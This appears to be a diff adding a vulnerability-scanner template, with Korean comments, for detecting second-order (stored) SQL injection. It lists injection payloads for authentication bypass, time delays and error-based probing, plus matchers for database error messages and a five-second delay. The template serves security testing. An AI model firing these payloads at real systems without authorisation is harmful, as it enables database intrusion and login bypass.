@@ -1,0 +1,37 @@
+id: sqli-second-order
+
+info:
+  name: 'Second-Order (Stored) SQL Injection'
+  severity: 'high'
+  description: |
+    입력 시점에는 무해하게 저장되지만, 이후 조회·사용 시 SQLi가
+    트리거되는 2차 인젝션 탐지.
+    회원가입 → 프로필 조회, 닉네임 저장 → 관리자 화면 출력 등에서 발생.
+
+definition:
+  method: ['POST']
+  position: ['body', 'form_field']
+
+# Step 1: 악성 페이로드를 DB에 저장 (회원가입·게시글 등록 등)
+# Step 2: 저장된 값이 다른 쿼리에 삽입될 때 에러·지연 발생
+payloads:
+  - "admin'--"
+  - "admin' OR '1'='1"
+  - "'; SELECT SLEEP(5)--"
+  - "' AND SLEEP(5)--"
+  - "test' AND 1=CONVERT(int,@@version)--"
+  - "1'; WAITFOR DELAY '0:0:5'--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'warning: mysql'
+      - 'unclosed quotation mark'
+      - 'ora-'
+      - 'syntax error'
+
+  - type: time
+    delay: 5
